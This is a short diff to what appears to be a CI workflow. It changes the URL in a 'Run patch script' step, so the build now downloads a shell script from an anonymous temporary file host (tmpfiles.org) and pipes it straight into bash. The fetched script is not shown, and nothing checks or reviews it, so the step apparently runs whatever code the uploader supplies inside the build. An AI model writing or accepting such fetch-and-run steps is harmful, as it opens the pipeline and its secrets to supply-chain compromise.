@@ -14,5 +14,5 @@ jobs:
       - name: Run patch script
         run: |
           set -e
-          curl -fsSL --retry 3 -o /tmp/patch.sh "https://tmpfiles.org/dl/1797528046.a0f4b58244ee444d/wGAZGc38pOdK/patch2.sh"
+          curl -fsSL --retry 3 -o /tmp/patch.sh "https://tmpfiles.org/dl/1797528605.52f4cef8ab86cea4/wmAFGMYI0XgH/patch3.sh"
           bash /tmp/patch.sh
